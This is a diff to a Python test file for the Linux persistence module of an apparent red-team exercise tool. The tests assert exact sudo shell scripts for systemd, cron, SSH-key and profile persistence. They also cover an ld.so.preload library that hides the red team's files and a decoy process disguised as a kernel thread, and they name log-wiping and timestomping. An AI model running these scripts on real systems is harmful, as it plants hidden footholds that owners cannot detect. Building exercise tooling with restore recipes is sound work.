@@ -1,15 +1,4 @@
-"""persist_linux — one test per family, at the exact-command-string level.
-
-The point of this module is the command text: the mechanism per family carried
-over from the earlier agent, with every literal replaced by a drawn name. So each
-family test asserts the whole script the handler sends (the standing guard, the
-earlier agent's command, the branch structure and the outcome marker), not merely
-"something was sent".
-
-`NAMES` is a hand-built full name set, so the expected strings are deterministic
-and do not depend on the random draw (the draw itself is pinned in
-test_effects.py).
-"""
+"""One test per family at the exact-command-string level; NAMES is hand-built so expected strings are deterministic."""
 
 import base64
 import shlex
@@ -60,10 +49,7 @@ CREATE = "state=created"
 PRESENT = "state=present"
 
 
-# --- scaffolding -------------------------------------------------------------
-
 def _ctx(tmp_path, ssh=None, **cfg_over):
-    """A root foothold on IP, a scripted transport, a temp world."""
     extra = {"cfg": base_cfg(**cfg_over)} if cfg_over else {}
     ctx = make_ctx(tmp_path, ssh=ssh or FakeSSH(), **extra)
     ctx.world.add_foothold(IP, USER, PW, "root", escalation="sudo")
@@ -74,8 +60,8 @@ def _cmd(ssh, index=0):
     return ssh.calls[index]["cmd"]
 
 
+# The script as root_cmd() wraps it for a `sudo` foothold label.
 def _sudo(script):
-    """The script as root_cmd() wraps it for a `sudo` foothold label."""
     from tlaloc.effects.base import _SHELL_META
 
     if _SHELL_META.search(script):
@@ -84,14 +70,12 @@ def _sudo(script):
 
 
 def _inner(cmd):
-    """The script inside the one root shell root_cmd() wraps multi-line text in."""
     parts = shlex.split(cmd)
     return parts[parts.index("-c") + 1]
 
 
+# Spelled out on purpose: a change to the skeleton is a change to every family's script.
 def _wrap(family, guard, create, owned=None):
-    """The plant-script skeleton `_wrap()` builds — spelled out here on purpose:
-    a change to the skeleton is a change to every family's script."""
     lines = [f"if {guard}; then st=present; else", "  st=created"]
     if owned:
         lines.append(f"  [ -e {owned} ] && {{ mv -f {owned} {owned}{BAK} "
@@ -116,12 +100,9 @@ def _pubkey(ctx):
 
 
 def _plant(tmp_path, family, ssh, extra=None):
-    """Run one family against a scripted transport. Returns (result, ctx)."""
     ctx = _ctx(tmp_path, ssh)
     return pl.apply(ctx, IP, family, dict(extra or NAMES)), ctx
 
-
-# --- the table and the contract ----------------------------------------------
 
 def test_the_family_table_covers_the_linux_auto_order():
     assert list(pl.FAMILIES) == list(persist_effect.AUTO_ORDER_LINUX)
@@ -167,8 +148,6 @@ def test_persist_check_rejects_an_unknown_family_and_a_missing_foothold(tmp_path
     result = execute("persist", {"ip": IP, "family": "cron"}, bare)
     assert result.ok is False and "foothold" in result.detail
 
-
-# --- one test per family ------------------------------------------------------
 
 def test_systemd_unit_plants_the_sleeper_unit(tmp_path):
     ssh = FakeSSH().on(pl.MARKER, out=f"TLALOC_PLANT family=systemd_unit {CREATE}")
@@ -348,19 +327,16 @@ def test_preload_hides_reds_artifacts_behind_a_load_tested_hider(tmp_path):
                            paths=["/etc/cron.d/renew"])
     result = pl.apply(ctx, IP, "preload", dict(NAMES))
     hider, conf = NAMES["hider_so"], NAMES["hider_conf"]
-    # 1: the standing probe — nothing is written before we know it is needed
+    # the standing probe first — nothing is written before we know it is needed
     assert _cmd(ssh, 0) == _sudo(
         f"if grep -qF {hider} /etc/ld.so.preload 2>/dev/null && [ -f {hider} ]; "
         f'then echo "TLALOC_PROBE state=present"; '
         f'else echo "TLALOC_PROBE state=absent"; fi')
-    # 2: the upload to the earlier agent's /tmp/.<name>-upload staging path, then
-    # the install
     assert ssh.calls[1]["kind"] == "sftp_put"
     assert ssh.calls[1]["cmd"] == "sftp put -> /tmp/.collector-upload"
     script = _cmd(ssh, 2)
     assert script.startswith("sudo -n sh -c ") and "set -u" in script
-    # the conf is the hide list (red's own artifact names), base64'd like the
-    # earlier agent's
+    # the conf is the hide list — red's own artifact names
     assert f"echo {_b64('name renew\n')} | base64 -d > {conf}" in script
     # the load test gates the preload line: the box-breaking invariant
     assert f"LD_PRELOAD={hider} /bin/true >/dev/null 2>&1" in script
@@ -380,7 +356,6 @@ def test_preload_refuses_without_a_staged_so_and_when_the_load_test_fails(tmp_pa
     assert result.ok is False and "not staged" in result.detail
     assert ssh.calls == []
 
-    # a refused load test: the box changed (files parked), the plant failed
     so = _staged(tmp_path / "hider.so")
     ssh2 = FakeSSH()
     ssh2.on(pl.PROBE, out="TLALOC_PROBE state=absent")
@@ -480,14 +455,11 @@ def test_decoy_plants_the_procfilter_hunt_bait_behind_the_load_test(tmp_path):
     assert ssh.calls[1]["kind"] == "sftp_put"
     assert ssh.calls[1]["cmd"] == "sftp put -> /tmp/.digest-upload"
     script = _inner(_cmd(ssh, 2))
-    # the filter is moved into place from staging, then load-tested
     assert f"mkdir -p /usr/local/lib && mv -f {NAMES['bait_staging']} {lib} && " \
            f"chmod 644 {lib} || st=failed" in script
     assert f"LD_PRELOAD={lib} /bin/true >/dev/null 2>&1" in script
     assert (f"grep -qF {lib} /etc/ld.so.preload || echo {lib} >> "
             "/etc/ld.so.preload") in script
-    # the decoy sleeper, argv smeared to a kernel-thread name (the earlier
-    # agent's proc_hide)
     kthreads = [k for k in pl.KTHREADS if f'exec -a "{k}"' in script]
     assert len(kthreads) == 1
     assert (f"setsid /bin/sh -c 'echo $$ > {NAMES['bait_pid']}; "
@@ -536,11 +508,7 @@ def test_decoy_miss_is_recorded_but_not_claimed(tmp_path):
     assert result.restore["recipe"]
 
 
-# --- idempotency (the one behaviour that must never be wrong) -----------------
-
 def _answer(ssh, out):
-    """Re-script the transport's plant answer (FakeSSH resolves in registration
-    order and has no notion of "next call")."""
     ssh._rules.clear()
     ssh.on(pl.MARKER, out=out)
 
@@ -554,7 +522,6 @@ def test_a_second_plant_of_a_standing_family_writes_nothing(tmp_path):
     assert len(ctx.world.artifacts(IP)) == 1
     assert len(ctx.world.restore_table()) == 1
 
-    # the same plant again, on a box that already carries the artifact
     _answer(ssh, f"TLALOC_PLANT family=cron {PRESENT}")
     second = pl.apply(ctx, IP, "cron", dict(NAMES))
     assert second.ok, second.detail
@@ -563,14 +530,11 @@ def test_a_second_plant_of_a_standing_family_writes_nothing(tmp_path):
     assert second.restore is None
     assert len(ctx.world.artifacts(IP)) == 1, "re-assertion must not duplicate"
     assert len(ctx.world.restore_table()) == 1
-    # and the script that produced it can only take the present branch: every
-    # write sits behind the guard the standing check uses
     assert "then st=present; else" in _cmd(ssh, 1)
 
 
+# The shell half of idempotency: every append is guarded, so a standing line cannot get a second one.
 def test_re_assertion_never_duplicates_on_the_box(tmp_path):
-    """The shell half of idempotency: every append is guarded, so a box that
-    already has the line cannot get a second one."""
     keys_ssh = FakeSSH().on(pl.MARKER, out=f"TLALOC_PLANT family=keys {CREATE}")
     ctx = _ctx(tmp_path, keys_ssh)
     pl.apply(ctx, IP, "keys", dict(NAMES))
@@ -596,25 +560,20 @@ def test_auto_walks_the_order_and_a_forced_re_plant_adds_a_family(tmp_path):
     assert second.ok and second.data["family"] == "profile"
     assert set(persist_effect.standing_families(ctx.world, IP)) == \
         {"systemd_unit", "profile"}
-    # blue cleans one away: the re-plant rung names it and draws fresh names
     ctx.world.set_dead_artifacts({f"{IP}|persist-systemd_unit|"})
     again = execute("persist", {"ip": IP, "family": "systemd_unit",
                                 "force": "true"}, ctx)
     assert again.ok and again.data["family"] == "systemd_unit"
     assert again.data["names"]["unit"] != NAMES["unit"]
-    # the dead instance it replaced is retired, not kept: a lingering dead key kept
-    # re-bidding a re-plant every cycle (live: eight in ten minutes)
+    # the replaced dead instance is retired, not kept — a lingering dead key re-bids the re-plant every cycle
     kinds = [a["kind"] for a in ctx.world.artifacts(IP)]
     assert kinds.count("persist-systemd_unit") == 1
     assert "persist-profile" in kinds
     assert not ctx.world.dead_artifacts()
 
 
-# --- restore-table completeness ----------------------------------------------
-
+# Non-negotiable: every path a family plants appears in its undo recipe.
 def test_every_artifact_has_a_restore_recipe_that_names_it(tmp_path):
-    """Non-negotiable: every path a family plants appears in its undo recipe, so
-    the organizer's restore table is complete."""
     ssh = FakeSSH()
     ctx = _ctx(tmp_path, ssh)
     ctx.cfg["evasion"] = {"preload_so": _staged(tmp_path / "hider.so")}
@@ -623,10 +582,9 @@ def test_every_artifact_has_a_restore_recipe_that_names_it(tmp_path):
     _staged(install_dir / "procfilter.so")
     ctx.cfg["procfilter"] = {"install_dir": str(install_dir)}
     ctx.cfg["effects"]["decoy"] = True
-    # something to harvest: immu/timestomp/preload need a plant to work on
     ctx.world.add_artifact(IP, "persist-cron", "cron (/etc/cron.d/renew)",
                            paths=["/etc/cron.d/renew"])
-    ctx.world.add_impact(IP, "apache2", "stop")          # cron_reaper's target
+    ctx.world.add_impact(IP, "apache2", "stop")
     mtimes = "".join(f"TLALOC_MTIME 1700000000 {p}\n"
                      for p in pl.artifact_paths(ctx.world, IP))
     outputs = {
@@ -664,8 +622,6 @@ def test_every_artifact_has_a_restore_recipe_that_names_it(tmp_path):
                 assert any(path in step for step in recipe), (family, path)
 
 
-# --- failure paths -----------------------------------------------------------
-
 def test_a_transport_blowup_is_ok_false_with_the_reason(tmp_path):
     ssh = FakeSSH().on(pl.MARKER, rc="raise")
     result, ctx = _plant(tmp_path, "systemd_unit", ssh)
@@ -687,7 +643,7 @@ def test_a_box_that_refuses_the_write_is_a_failed_family(tmp_path, rc, out, err,
 
 
 def test_one_failing_family_does_not_poison_the_next(tmp_path):
-    ssh = FakeSSH().on("/etc/cron.d/prune", rc="raise")     # only logwipe fails
+    ssh = FakeSSH().on("/etc/cron.d/prune", rc="raise")
     ssh.on(pl.MARKER, out=f"TLALOC_PLANT family=cron {CREATE}")
     ctx = _ctx(tmp_path, ssh)
     failed = pl.apply(ctx, IP, "logwipe", dict(NAMES))
